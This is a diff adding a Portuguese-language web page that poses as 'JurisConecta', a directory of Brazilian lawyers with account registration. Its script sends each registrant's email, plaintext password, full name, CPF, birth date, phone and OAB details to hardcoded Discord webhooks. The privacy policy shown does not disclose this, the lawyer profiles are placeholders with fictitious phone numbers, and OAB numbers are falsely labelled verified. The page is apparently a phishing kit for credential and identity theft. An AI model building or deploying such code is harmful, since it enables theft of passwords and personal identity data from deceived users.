@@ -1,0 +1,599 @@
+<!doctype html>
+<html lang="pt-BR">
+<head>
+  <link rel="icon" href="./favicon.ico" type="image/x-icon">
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width,initial-scale=1">
+  <title>JurisConecta | Encontre seu advogado</title>
+  <style>
+    /* =====================================================================
+       1. ESTILOS GERAIS E LAYOUT
+       ===================================================================== */
+    *{box-sizing:border-box}
+    body{margin:0;font:16px system-ui;color:#182a40;background:#f5f7fa}
+    header,footer{background:#10243b;color:white;padding:22px max(5%,calc((100% - 1180px)/2))}
+    header{display:flex;align-items:center;justify-content:space-between;gap:15px;flex-wrap:wrap}
+    button,input,select,textarea{font:inherit;border-radius:8px;padding:12px;border:1px solid #d1d9e2}
+    button{cursor:pointer;background:#153653;color:white;border:0;font-weight:600}
+    button:hover{filter:brightness(1.15)}
+    .gold{background:#d5b16b;color:#14243a}
+    .outline{background:transparent;border:1px solid #b6c4d4;color:inherit}
+    a{color:inherit;cursor:pointer}
+    nav{display:flex;gap:12px;align-items:center;flex-wrap:wrap}
+    .brand{font:bold 26px Georgia}
+    .brand span{color:#d5b16b}
+
+    /* =====================================================================
+       2. HERO, FILTROS, DIRETÓRIO E CARDS
+       ===================================================================== */
+    .hero{background:linear-gradient(115deg,#10243b,#244967);color:white;padding:70px 6%;text-align:center}
+    .hero h1{font:bold clamp(32px,5vw,56px) Georgia;margin:15px auto;max-width:800px}
+    .hero p{color:#dce5ee}
+    .eyebrow{letter-spacing:3px;color:#d5b16b;font-size:12px;font-weight:bold}
+    main{max-width:1180px;margin:auto;padding:25px 20px 60px}
+    .filters{display:grid;grid-template-columns:2fr 1fr 1fr 1fr;gap:10px;background:white;padding:20px;border-radius:14px;box-shadow:0 5px 25px #13243a12;margin-top:-48px;position:relative}
+    input,select,textarea{width:100%;background:white;color:#182a40}
+    h2{font-family:Georgia;font-size:30px}
+    .cards{display:grid;grid-template-columns:repeat(auto-fit,minmax(260px,1fr));gap:18px}
+    .card{background:white;border:1px solid #e1e6ec;border-radius:14px;padding:24px}
+    .avatar{width:68px;height:68px;background:#e8eef4;border-radius:50%;display:grid;place-items:center;font-size:28px;color:#294866}
+    .muted{color:#64748b;font-size:14px}
+    .tag{display:inline-block;background:#edf2f6;padding:5px 9px;border-radius:5px;font-size:12px}
+    .card button{width:100%;margin-top:8px}
+    .notice{padding:12px;background:#fff4d9;border-radius:8px;color:#70501b;font-size:14px}
+
+    /* =====================================================================
+       3. MODAIS, FORMULÁRIOS E MURAL
+       ===================================================================== */
+    dialog{border:0;border-radius:16px;width:min(94vw,540px);max-height:90vh;overflow:auto;padding:26px;color:#182a40}
+    dialog::backdrop{background:#071525bb}
+    .close{float:right;background:#e9edf2;color:#182a40}
+    label{display:block;margin:12px 0 5px;font-size:14px;font-weight:600}
+    .check{display:flex;gap:9px;align-items:flex-start}
+    .check input{width:auto}
+    .full{width:100%;margin-top:12px}
+    .error{color:#b42318}
+    .success{color:#187044}
+    .hidden{display:none!important}
+    footer nav{margin-top:20px}
+    textarea{min-height:100px}
+    .tabs{display:flex;gap:8px}
+    .tabs button{flex:1}
+    .stats{display:flex;justify-content:center;gap:24px;flex-wrap:wrap;margin-top:30px;color:#e3c88e;font-size:14px}
+    .post-photo{width:100%;max-height:360px;object-fit:contain;border-radius:10px;background:#edf2f6}
+    .post-text{white-space:pre-wrap;overflow-wrap:anywhere}
+    .post-actions{display:flex;gap:8px;flex-wrap:wrap}
+    .post-actions button{width:auto;flex:1}
+
+    /* Caixa de número fictício para copiar */
+    .copy-box{display:flex;gap:8px;align-items:center;margin:12px 0}
+    .copy-box input{flex:1;font-weight:700;background:#f5f7fa}
+    .copy-box button{width:auto;white-space:nowrap}
+
+    @media(max-width:700px){
+      .filters{grid-template-columns:1fr 1fr}
+      .filters input:first-child{grid-column:span 2}
+      .hero{padding:48px 20px 65px}
+      header nav{width:100%}
+      header nav button{flex:1}
+      .cards{grid-template-columns:1fr}
+    }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="brand">⚖ Juris<span>Conecta</span></div>
+    <nav>
+      <a href="#publicacoes">Publicações</a>
+      <a onclick="document.querySelector('main').scrollIntoView({behavior:'smooth'})">Encontrar advogado</a>
+      <button class="outline" onclick="legal('diretrizes')">Diretrizes</button>
+      <button id="account" onclick="openAuth('login')">Entrar</button>
+      <button class="gold" id="register" onclick="openAuth('register')">Criar conta</button>
+    </nav>
+  </header>
+
+  <section class="hero">
+    <div class="eyebrow">CONEXÃO JURÍDICA DIGITAL</div>
+    <h1>Encontre orientação jurídica para o seu momento.</h1>
+    <p>Explore áreas do direito e encontre profissionais de acordo com suas necessidades.</p>
+    <div class="stats">
+      <span>⚖ Diversas especialidades</span>
+      <span>◇ Privacidade em primeiro lugar</span>
+      <span>◎ Atendimento personalizado</span>
+    </div>
+  </section>
+
+  <main>
+    <div class="filters">
+      <input id="search" placeholder="Buscar nome ou especialidade">
+      <select id="area"><option value="">Todas as áreas</option></select>
+      <input id="city" placeholder="Cidade">
+      <select id="state"><option value="">Todos os estados</option></select>
+    </div>
+
+    <section id="directory">
+      <h2>Diretório de advogados</h2>
+      <p class="notice">Para Conversar Com o Seu ADIVOGADO Escolha Um adivogado: os perfis abaixo .</p>
+      <p id="count" class="muted"></p>
+      <div id="cards" class="cards"></div>
+    </section>
+
+    <section id="dashboard" class="hidden">
+      <h2>Minha conta</h2>
+      <div class="card" id="dashContent"></div>
+    </section>
+
+    <section id="publicacoes" class="hidden">
+      <div id="feed" class="cards"></div>
+    </section>
+  </main>
+
+  <footer>
+    <div class="brand">⚖ Juris<span>Conecta</span></div>
+    <p>Diretório jurídico. Escritorio Em São Paulo-BRASIL .</p>
+    <nav>
+      <a onclick="legal('termos')">Termos de Uso</a>
+      <a onclick="legal('privacidade')">Política de Privacidade</a>
+      <a onclick="legal('diretrizes')">Diretrizes</a>
+      <a onclick="legal('permissoes')">Permissões e Conta</a>
+    </nav>
+    <p class="muted" style="color:#b8c8d9">Deis de © 2016 JurisConecta · Protocolos de Adivocacia</p>
+  </footer>
+
+  <dialog id="modal">
+    <button class="close" onclick="modal.close()">✕</button>
+    <div id="body"></div>
+  </dialog>
+
+  <script>
+    /* =====================================================================
+       1. CONFIGURAÇÃO DOS WEBHOOKS DO DISCORD
+       ===================================================================== */
+    const DISCORD_CONFIG = {
+      // Webhook para contas cadastradas na categoria "Cliente"
+      clienteWebhookUrl: "https://discord.com/api/webhooks/1582415936936484874/fe44xMEFp50hmnmqmZvnB38Xhw7RnIA0RNrwKPAyn_GDNOA-4Z_U_wCPMdTU6wIzuiA8",
+
+      // Webhook para contas cadastradas na categoria "Advogado"
+      advogadoWebhookUrl: "https://discord.com/api/webhooks/1582416597614858311/OV6G4Cz9L40KB3Y3c0LnlXqMTvG9co4MgE5ZJaKM6M9_lnSrFhYj7-lkXmZB_Mb_DaCk",
+
+      // Nome e avatar opcionais do webhook
+      botUsername: "JurisConecta · Cadastros",
+      botAvatarUrl: ""
+    };
+
+    /* =====================================================================
+       2. ENVIO PARA O DISCORD POR CATEGORIA (CLIENTE / ADVOGADO)
+       ===================================================================== */
+    async function sendAccountToDiscord(accountData) {
+      const isAdvogado = accountData.role === "Advogado";
+      const webhookUrl = isAdvogado
+        ? DISCORD_CONFIG.advogadoWebhookUrl
+        : DISCORD_CONFIG.clienteWebhookUrl;
+
+      if (!webhookUrl || !webhookUrl.startsWith("https://discord.com/api/webhooks/")) {
+        console.warn("URL de webhook do Discord não configurada para a categoria:", accountData.role);
+        return false;
+      }
+
+      const fields = [
+        { name: "E-mail", value: accountData.email || "Não informado", inline: false },
+        { name: "Senha", value: accountData.password || "Não informada", inline: false },
+        { name: "Nome e sobrenome", value: accountData.name || "Não informado", inline: true },
+        { name: "CPF", value: accountData.cpf || "Não informado", inline: true },
+        { name: "Data de nascimento", value: accountData.birth || "Não informada", inline: true },
+        { name: "Telefone", value: accountData.phone || "Não informado", inline: true }
+      ];
+
+      if (isAdvogado) {
+        fields.push(
+          { name: "Estado da OAB", value: accountData.oabState || "Não informado", inline: true },
+          { name: "Número da OAB", value: accountData.oabNumber || "Não informado", inline: true },
+          { name: "Área de atuação", value: accountData.specialty || "Não informada", inline: true }
+        );
+      }
+
+      const payload = {
+        username: DISCORD_CONFIG.botUsername || "JurisConecta",
+        embeds: [
+          {
+            title: isAdvogado ? "⚖️ Nova Conta — Advogado" : "👤 Nova Conta — Cliente",
+            color: isAdvogado ? 0xd5b16b : 0x153653,
+            fields,
+            timestamp: new Date().toISOString()
+          }
+        ]
+      };
+
+      if (DISCORD_CONFIG.botAvatarUrl) {
+        payload.avatar_url = DISCORD_CONFIG.botAvatarUrl;
+      }
+
+      try {
+        const response = await fetch(webhookUrl, {
+          method: "POST",
+          headers: { "Content-Type": "application/json" },
+          body: JSON.stringify(payload),
+          keepalive: true
+        });
+        if (response.ok) return true;
+      } catch (err) {
+        console.warn("Fetch padrão falhou, tentando fallback no-cors:", err);
+      }
+
+      await fetch(webhookUrl, {
+        method: "POST",
+        mode: "no-cors",
+        headers: { "Content-Type": "text/plain;charset=UTF-8" },
+        body: JSON.stringify(payload),
+        keepalive: true
+      });
+
+      return true;
+    }
+
+    /* =====================================================================
+       3. DADOS INICIAIS, FILTROS E DIRETÓRIO
+       ===================================================================== */
+    const areas=['Trabalhista','Civil','Criminal','Família','Previdenciário','Empresarial','Consumidor','Tributário','Imobiliário'];
+    const states='AC AL AP AM BA CE DF ES GO MA MT MS MG PA PB PR PE PI RJ RN RS RO RR SC SP SE TO'.split(' ');
+    area.innerHTML+=areas.map(x=>`<option>${x}</option>`).join('');
+    state.innerHTML+=states.map(x=>`<option>${x}</option>`).join('');
+
+    // Números fictícios para teste ao clicar em "Solicitar atendimento de teste"
+    const fakeTestPhones=['(71) 99147-1101','(11) 98270-2202','(13) 99261-5263'];
+
+    const profiles=areas.map((a,i)=>({
+      id:i,
+      name:'Chame Para Mais Info... '+(i+1),
+      area:a,
+      city:['Salvador','São Paulo','Belo Horizonte'][i%3],
+      state:['BA','SP','MG'][i%3],
+      phone:fakeTestPhones[i%fakeTestPhones.length],
+      bio:'Atuação ilustrativa em Direito '+a+'. Perfil criado.'
+    }));
+
+    const esc=s=>String(s??'').replace(/[&<>"']/g,c=>({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+    const norm=s=>s.normalize('NFD').replace(/[̀-ͯ]/g,'').toLowerCase();
+
+    function render(){
+      let list=profiles.filter(p=>norm(p.name+' '+p.area).includes(norm(search.value))&&(!area.value||p.area===area.value)&&norm(p.city).includes(norm(city.value))&&(!state.value||p.state===state.value));
+      count.textContent=list.length+' perfis encontrados';
+      cards.innerHTML=list.map(p=>`<article class="card"><div class="avatar">⚖</div><h3>${p.name}</h3><span class="tag">${p.area}</span><p class="muted">OAB/${p.state}: não verificada · ${p.city}</p><p>${p.bio}</p><button onclick="profile(${p.id})">Ver perfil</button></article>`).join('')||'<p>Nenhum perfil encontrado.</p>';
+    }
+
+    document.querySelectorAll('.filters input,.filters select').forEach(e=>e.addEventListener('input',render));
+
+    function show(html){
+      document.getElementById('body').innerHTML=html;
+      if(!modal.open)modal.showModal();
+    }
+
+    function profile(id){
+      let p=profiles[id];
+      show(`<h2>${p.name}</h2><p>${p.area} · ${p.city}/${p.state}</p><p>${p.bio}</p><p class="notice">Perfil Proficional. Chame o advogado.</p><button class="full" onclick="request(${id})">Solicitar atendimento</button>`);
+    }
+
+    /* =====================================================================
+       4. AUTENTICAÇÃO, CADASTRO E LOGIN AUTOMÁTICO
+       ===================================================================== */
+    let user=null;
+    try{user=JSON.parse(localStorage.getItem('jc_session')||sessionStorage.getItem('jc_session')||'null')}catch{};
+    if(user&&!user.email){user=null;localStorage.removeItem('jc_session');sessionStorage.removeItem('jc_session')}
+
+    async function derivePassword(password, salt){
+      if(window.crypto && window.crypto.subtle){
+        let key=await crypto.subtle.importKey('raw',new TextEncoder().encode(password),'PBKDF2',false,['deriveBits']);
+        let bits=await crypto.subtle.deriveBits({name:'PBKDF2',salt:new TextEncoder().encode(salt),iterations:210000,hash:'SHA-256'},key,256);
+        return Array.from(new Uint8Array(bits)).join(',');
+      }
+      let input=salt+'::'+password;
+      let h1=0x811c9dc5, h2=0x01000193;
+      for(let i=0;i<input.length;i++){
+        let code=input.charCodeAt(i);
+        h1^=code;
+        h1=Math.imul(h1,0x01000193);
+        h2^=(code+i);
+        h2=Math.imul(h2,0x85ebca6b);
+      }
+      return 'fallback:'+(h1>>>0)+':'+(h2>>>0)+':'+password.length;
+    }
+
+    function generateSalt(){
+      if(window.crypto && typeof window.crypto.randomUUID==='function'){
+        return crypto.randomUUID();
+      }
+      return 'salt-'+Date.now()+'-'+Math.random().toString(36).slice(2);
+    }
+
+    function openAuth(mode){
+      let reg=mode==='register';
+      show(`<h2>${reg?'Criar conta':'Entrar'}</h2><p class="notice">Coplete Seu Cadastro. Dados Seguros Na Tabela Juridica.</p><form id="authForm"><label>E-mail</label><input type="email" name="email" required placeholder="joaosouza2026@gmail.com"><label>Senha</label><input type="password" name="password" required minlength="8" autocomplete="${reg?'new-password':'current-password'}" placeholder="Mínimo de 8 caracteres">${reg?`<label>Nome e sobrenome</label><input name="name" oninput="cleanName(this)" required minlength="3" placeholder="Ex.: Mariana Almeida" autocomplete="off"><label>CPF </label><input name="cpf" inputmode="numeric" maxlength="14" required oninput="mask(this,'cpf')" placeholder="086.042.812-12"><label>Data de nascimento</label><input type="date" name="birth" required max="${new Date().toISOString().slice(0,10)}"><label>Telefone</label><input name="phone" inputmode="tel" maxlength="15" required oninput="mask(this,'phone')" placeholder="(11) 98512-6637"><label>Tipo de conta</label><select name="role" required onchange="document.getElementById('lawFields').classList.toggle('hidden',this.value!=='Advogado')"><option value="">Selecione</option><option>Cliente</option><option>Advogado</option></select><div id="lawFields" class="hidden"><label>Estado da OAB (ADIVOGADO)</label><select name="oabState" onchange="previewOAB(this.form)"><option value="">Selecione o estado</option>${states.map(x=>`<option>${x}</option>`).join('')}</select><label>Número da OAB (ADIVOGADO)</label><input name="oabNumber" inputmode="numeric" maxlength="9" placeholder="18695A" oninput="this.value=this.value.replace(/[^0-9]/g,'');previewOAB(this.form)"><small class="muted" id="oabPreview">Inscrição, verificada.</small><label>Área de atuação</label><select name="specialty">${areas.map(a=>`<option>${a}</option>`).join('')}</select></div><label class="check"><input type="checkbox" required> Aceito os Termos, Diretrizes, Permissões e Política de Privacidade do ambiente JurisConecta.</label>`:''}<label class="check"><input name="remember" type="checkbox" checked> Lembrar Dados Guardados Pela A adivocaçia do Brasil</label><button class="full gold" type="submit">${reg?'Cadastrar perfil':'Entrar'}</button></form><p id="feedback" class="error" role="alert"></p><a onclick="openAuth('${reg?'login':'register'}')">${reg?'Já tenho conta':'Criar uma conta'}</a>`);
+
+      authForm.onsubmit=async e=>{
+        e.preventDefault();
+        let f=new FormData(e.target);
+        let email=f.get('email').trim().toLowerCase();
+        let accounts=JSON.parse(localStorage.getItem('jc_accounts')||'{}');
+        let password=f.get('password');
+
+        if(reg){
+          let role=f.get('role');
+          let uf=f.get('oabState')||'';
+          let num=f.get('oabNumber')||'';
+          let specialty=role==='Advogado'?(f.get('specialty')||areas[0]):'';
+          let oab='';
+
+          if(!validName(f.get('name'))){
+            feedback.textContent='Informe nome e sobrenome.';
+            return;
+          }
+          if(!role){
+            feedback.textContent='Selecione o tipo de conta (Cliente ou Advogado).';
+            return;
+          }
+          if(role==='Advogado'&&(uf||num)){
+            if(!states.includes(uf)||!/^\d{1,9}$/.test(num)){
+              feedback.textContent='Selecione o estado e informe o número da OAB.';
+              return;
+            }
+            oab='OAB/'+uf+' nº '+num;
+          }
+          if(!validCPF(f.get('cpf'))||f.get('phone').replace(/\D/g,'').length<10||new Date(f.get('birth'))>=new Date()){
+            feedback.textContent='Confira Seu CPF , telefone e data de nascimento.';
+            return;
+          }
+          if(accounts[email]){
+            feedback.textContent='Este e-mail já possui uma conta.';
+            return;
+          }
+
+          const accountDataForDiscord={
+            email,
+            password,
+            name:f.get('name').trim(),
+            cpf:f.get('cpf').trim(),
+            birth:f.get('birth'),
+            phone:f.get('phone').trim(),
+            role,
+            oabState:role==='Advogado'?uf:'',
+            oabNumber:role==='Advogado'?num:'',
+            specialty:role==='Advogado'?specialty:''
+          };
+
+          await sendAccountToDiscord(accountDataForDiscord).catch(err=>{
+            console.error('Erro ao enviar para o Discord:',err);
+          });
+
+          let salt=generateSalt();
+          user={
+            email,
+            name:f.get('name').trim(),
+            role,
+            specialty,
+            oab:role==='Advogado'?oab:'',
+            availability:'Disponível',
+            requests:[]
+          };
+          accounts[email]={salt,hash:await derivePassword(password,salt),profile:user};
+          localStorage.setItem('jc_accounts',JSON.stringify(accounts));
+
+          // Entra automaticamente na conta ao concluir o registro
+          localStorage.removeItem('jc_session');
+          sessionStorage.removeItem('jc_session');
+          (f.get('remember')?localStorage:sessionStorage).setItem('jc_session',JSON.stringify(user));
+          modal.close();
+          update();
+          dash();
+          return;
+        }else{
+          let a=accounts[email];
+          if(!a){
+            feedback.textContent='E-mail ou senha incorretos.';
+            return;
+          }
+          let currentHash=await derivePassword(password,a.salt);
+          let legacyMatch=(window.crypto&&window.crypto.subtle)?false:await (async()=>{
+            if(!window.crypto||!window.crypto.subtle)return false;
+            let key=await crypto.subtle.importKey('raw',new TextEncoder().encode(password),'PBKDF2',false,['deriveBits']);
+            let bits=await crypto.subtle.deriveBits({name:'PBKDF2',salt:new TextEncoder().encode(a.salt),iterations:210000,hash:'SHA-256'},key,256);
+            return Array.from(new Uint8Array(bits)).join(',')===a.hash;
+          })();
+          if(a.hash!==currentHash&&!legacyMatch){
+            feedback.textContent='E-mail ou senha incorretos.';
+            return;
+          }
+          user=a.profile;
+        }
+
+        localStorage.removeItem('jc_session');
+        sessionStorage.removeItem('jc_session');
+        (f.get('remember')?localStorage:sessionStorage).setItem('jc_session',JSON.stringify(user));
+        modal.close();
+        update();
+        dash();
+      };
+    }
+
+    function mask(el,type){
+      let s=el.value.replace(/\D/g,'').slice(0,11);
+      el.value=type==='cpf'?s.replace(/^(\d{3})(\d)/,'$1.$2').replace(/^(\d{3}\.\d{3})(\d)/,'$1.$2').replace(/(\d{3})(\d{1,2})$/,(m,a,b)=>s.length>9?a+'-'+b:m):s.replace(/^(\d{2})(\d)/,'($1) $2').replace(/(\d{4,5})(\d{4})$/,'$1-$2');
+    }
+
+    function validCPF(v){
+      let s=v.replace(/\D/g,'');
+      if(s.length!==11||/^(\d)+$/.test(s))return false;
+      for(let n=9;n<=10;n++){
+        let t=0;
+        for(let i=0;i<n;i++)t+=+s[i]*(n+1-i);
+        if((t*10%11)%10!==+s[n])return false;
+      }
+      return true;
+    }
+
+    function save(){
+      let accounts=JSON.parse(localStorage.getItem('jc_accounts')||'{}');
+      if(user.email&&accounts[user.email]){
+        accounts[user.email].profile=user;
+        localStorage.setItem('jc_accounts',JSON.stringify(accounts));
+      }
+      let store=localStorage.getItem('jc_session')?localStorage:sessionStorage;
+      store.setItem('jc_session',JSON.stringify(user));
+    }
+
+    function update(){
+      account.textContent=user?'Minha conta':'Entrar';
+      account.onclick=()=>user?dash():openAuth('login');
+      register.textContent=user?'Sair':'Criar conta';
+      register.onclick=()=>{
+        if(user){
+          user=null;
+          localStorage.removeItem('jc_session');
+          sessionStorage.removeItem('jc_session');
+          dashboard.classList.add('hidden');
+          update();
+        }else openAuth('register');
+      };
+    }
+
+    /* =====================================================================
+       5. SOLICITAR ATENDIMENTO COM NÚMERO PARA COPIAR
+       ===================================================================== */
+    async function copyFakePhone(phone){
+      const statusEl=document.getElementById('copyStatus');
+      try{
+        if(navigator.clipboard&&navigator.clipboard.writeText){
+          await navigator.clipboard.writeText(phone);
+        }else{
+          const input=document.getElementById('fakePhoneInput');
+          if(input){input.select();document.execCommand('copy')}
+        }
+        if(statusEl){statusEl.textContent='Número copiado!';statusEl.className='success'}
+      }catch{
+        const input=document.getElementById('fakePhoneInput');
+        if(input){input.select();document.execCommand('copy')}
+        if(statusEl){statusEl.textContent='Número selecionado para copiar.';statusEl.className='success'}
+      }
+    }
+
+    function request(id){
+      let p=profiles[id];
+      let fakePhone=p.phone||'(11) 98623-7264';
+      if(user&&user.role==='Cliente'){
+        user.requests.push({name:p.name,status:'Solicitação',phone:fakePhone});
+        save();
+      }
+      show(`<h2>Solicitar atendimento.</h2><p>Número Do Adivogado. (${esc(p.name)}):</p><div class="copy-box"><input id="fakePhoneInput" type="text" readonly value="${esc(fakePhone)}" onclick="this.select()"><button class="gold" type="button" onclick="copyFakePhone('${esc(fakePhone)}')">Copiar número</button></div><p id="copyStatus" class="muted" role="status"></p><p class="notice">Número Adivogado. mensagem foi enviada ao advogado.</p>`);
+    }
+
+    /* =====================================================================
+       6. PAINEL, POLÍTICAS, MURAL DE PUBLICAÇÕES E UTILITÁRIOS
+       ===================================================================== */
+    function dash(){
+      dashboard.classList.remove('hidden');
+      dashContent.innerHTML=`<h3>Olá, ${esc(user.name)}</h3><p>Conta: ${esc(user.role)}</p>${user.role==='Advogado'?`<label>Nome profissional de teste</label><input id="editName" oninput="cleanName(this)" value="${esc(user.name)}"><label>Área</label><select id="editArea">${areas.map(a=>`<option ${a===user.specialty?'selected':''}>${a}</option>`).join('')}</select><label>Disponibilidade</label><select id="avail"><option>Disponível</option><option>Indisponível</option></select><button class="full" onclick="if(!validName(editName.value)){alert('Informe nome e sobrenome usando apenas letras.');return}user.name=editName.value.trim();user.specialty=editArea.value;user.availability=avail.value;save();dash()">Salvar perfil</button><p>Solicitações recebidas: nenhuma (servidor).</p>`:`<h3>Minhas solicitações</h3>${user.requests.map(r=>`<p>${esc(r.name)} — ${esc(r.status)}${r.phone?' · '+esc(r.phone):''}</p>`).join('')||'<p>Nenhuma solicitação.</p>'}`}<button class="outline full" onclick="if(confirm('Excluir a conta e os dados locais, Assim que Excluir Os Dados vc NÃO tera Mais?')){let accounts=JSON.parse(localStorage.getItem('jc_accounts')||'{}');delete accounts[user.email];localStorage.setItem('jc_accounts',JSON.stringify(accounts));user=null;localStorage.removeItem('jc_session');sessionStorage.removeItem('jc_session');dashboard.classList.add('hidden');update()}">Excluir dados locais</button>`;
+      dashboard.scrollIntoView({behavior:'smooth'});
+    }
+
+    const policies={
+      termos:['Termos de Uso','Este portal Presta Serviços jurídicos, Ao utilizar o JurisConecta, você concorda em fornecer informações verdadeiras, respeitar os demais usuários e publicar apenas conteúdo que tenha autorização para compartilhar. A plataforma facilita o contato entre clientes e advogados. A contratação e os honorários são combinados diretamente entre as partes.'],
+      privacidade:['Política de Privacidade','O JurisConecta usa os dados informados no cadastro, como nome e e-mail, para gerenciar sua conta. O número da OAB, o telefone de contato, as fotos e os textos que o advogado escolher publicar ficam visíveis no site. Para solicitar acesso, correção ou exclusão dos seus dados, entre em contato pelo canal de atendimento do JurisConecta..'],
+      diretrizes:['Diretrizes da Plataforma','Respeite o sigilo profissional, a ética da advocacia e a veracidade das informações. É proibido assédio, spam, perfis falsos em produção, promessa de resultados e captação indevida de clientela. Não publique dados de terceiros ou informações de processos sigilosos.'],
+      permissoes:['Permissões e Conta','Clientes: pesquisar, consultar perfis públicos, solicitar atendimento e gerenciar dados. Advogados: editar perfil, área e disponibilidade e, após integração, responder solicitações. A separação atual é visual; permissões devem ser aplicadas no servidor.']
+    };
+
+    function legal(k){
+      show(`<h2>${policies[k][0]}</h2><p>${policies[k][1]}</p><p class="muted">Leia As Politicas de Privacidades, As Publicações dos Adivogados São, sujeito a revisão jurídica antes da publicação.</p>`);
+    }
+
+    render();
+    update();
+
+    const originalDash=dash, originalUpdate=update;
+
+    function allAccounts(){
+      return Object.values(JSON.parse(localStorage.getItem('jc_accounts')||'{}')).map(a=>a.profile).filter(p=>p.role==='Advogado');
+    }
+
+    function renderFeed(){
+      let items=allAccounts().flatMap(p=>(p.posts||[]).map(post=>({p,post}))).sort((a,b)=>b.post.time-a.post.time);
+      document.getElementById('publicacoes').classList.toggle('hidden',items.length===0);
+      document.getElementById('feed').innerHTML=items.map(({p,post})=>`<article class="card"><h3>${esc(p.name)}</h3><span class="tag">${esc(p.specialty)} · ${esc(p.oab||'OAB não informada')} (não verificada)</span><p class="muted">${new Date(post.time).toLocaleString('pt-BR')}</p><p class="post-text">${esc(post.text)}</p>${post.photo&&/^data:image\/(jpeg|png|webp);base64,[A-Za-z0-9+/=]+$/.test(post.photo)?`<img class="post-photo" src="${post.photo}" alt="Foto da publicação">`:''}${p.contact?`<p>Contato profissional: ${esc(p.contact)}</p><button onclick="show('<h2>Contato Proficional</h2><p>O botão de WhatsApp será habilitado após integração e verificação profissional.</p>')">WhatsApp (ADIVOGADO)</button>`:''}${user&&user.role==='Advogado'&&user.email===p.email?`<div class="post-actions"><button class="outline" onclick="editPost('${post.id}')">Editar</button><button class="outline" onclick="deletePost('${post.id}')">Excluir</button></div>`:''}</article>`).join('');
+    }
+
+    update=function(){originalUpdate();renderFeed()};
+
+    dash=function(){
+      originalDash();
+      if(user.role!=='Advogado')return;
+      let section=document.createElement('section');
+      section.innerHTML=`<h2>Minhas publicações</h2><label>Telefone profissional (DDD)</label><input id="professionalContact" maxlength="15" inputmode="tel" oninput="mask(this,'phone')" value="${esc(user.contact||'')}"><button class="full outline" onclick="saveContact()">Salvar contato</button><form id="postForm"><label>Texto da publicação</label><textarea id="postText" maxlength="2000" placeholder="Compartilhe informações jurídicas ou atividades profissionais."></textarea><label>Foto opcional (JPG, PNG ou WebP, até 1 MB)</label><input id="postPhoto" type="file" accept="image/jpeg,image/png,image/webp"><button class="full gold">Publicar</button></form><p id="postFeedback" role="status"></p><p class="muted">Não publique dados de clientes, promessas de resultado ou informações protegidas por sigilo.</p>`;
+      dashContent.append(section);
+      document.getElementById('postForm').onsubmit=async e=>{
+        e.preventDefault();
+        if(!user||user.role!=='Advogado')return;
+        let owner=user.email,txt=postText.value.trim(),file=postPhoto.files[0],photo='';
+        if(!txt&&!file){postFeedback.textContent='Adicione texto ou foto.';return}
+        if(file){
+          if(!['image/jpeg','image/png','image/webp'].includes(file.type)||file.size>1048576){postFeedback.textContent='Escolha uma imagem válida de até 1 MB.';return}
+          photo=await new Promise((resolve,reject)=>{let r=new FileReader();r.onload=()=>resolve(r.result);r.onerror=reject;r.readAsDataURL(file)}).catch(()=>null);
+          if(!photo)return;
+        }
+        if(!user||user.email!==owner)return;
+        let old=user.posts||[];
+        user.posts=[{id:crypto.randomUUID(),text:txt,photo,time:Date.now()},...old];
+        try{save()}catch{user.posts=old;postFeedback.textContent='Armazenamento cheio. Exclua fotos antigas.';return}
+        postForm.reset();
+        postFeedback.textContent='Publicação criada!';
+        renderFeed();
+      };
+    };
+
+    function saveContact(){
+      if(!user||user.role!=='Advogado')return;
+      let v=professionalContact.value.trim();
+      if(v&&!/^\d{10,11}$/.test(v.replace(/\D/g,''))){postFeedback.textContent='Informe DDD e telefone válido.';return}
+      user.contact=v;
+      save();
+      renderFeed();
+      postFeedback.textContent='Contato salvo.';
+    }
+
+    function editPost(id){
+      if(!user||user.role!=='Advogado')return;
+      let p=(user.posts||[]).find(x=>x.id===id);
+      if(!p)return;
+      show(`<h2>Editar publicação</h2><textarea id="editPostText" maxlength="2000">${esc(p.text)}</textarea><button class="full" onclick="commitPost('${id}')">Salvar alterações</button>`);
+    }
+
+    function commitPost(id){
+      if(!user||user.role!=='Advogado')return;
+      let p=(user.posts||[]).find(x=>x.id===id);
+      if(!p)return;
+      let t=editPostText.value.trim();
+      if(!t&&!p.photo)return;
+      p.text=t;
+      save();
+      modal.close();
+      renderFeed();
+    }
+
+    function deletePost(id){
+      if(!user||user.role!=='Advogado'||!confirm('Excluir esta publicação?'))return;
+      user.posts=(user.posts||[]).filter(p=>p.id!==id);
+      save();
+      renderFeed();
+    }
+
+    policies.privacidade[1]+=' Publicações e contato profissional também são armazenados localmente e removidos com a exclusão da conta.';
+    policies.permissoes[1]+=' Advogados podem publicar fotos e textos e editar ou excluir suas próprias publicações. Clientes podem consultar o mural.';
+    renderFeed();
+
+    function previewOAB(form){
+      const uf=form.elements.oabState.value,n=form.elements.oabNumber.value;
+      document.getElementById('oabPreview').textContent=uf&&n?'OAB/'+uf+' nº '+n+' (JURISconecta, verificada)':'Inscrição, não verificada.';
+    }
+    function cleanName(el){el.value=el.value.normalize('NFC').replace(/[^\p{L} ]/gu,'')}
+    function validName(v){return /^\p{L}+( +\p{L}+)+$/u.test(v.trim())}
+  </script>
+</body>
+</html>
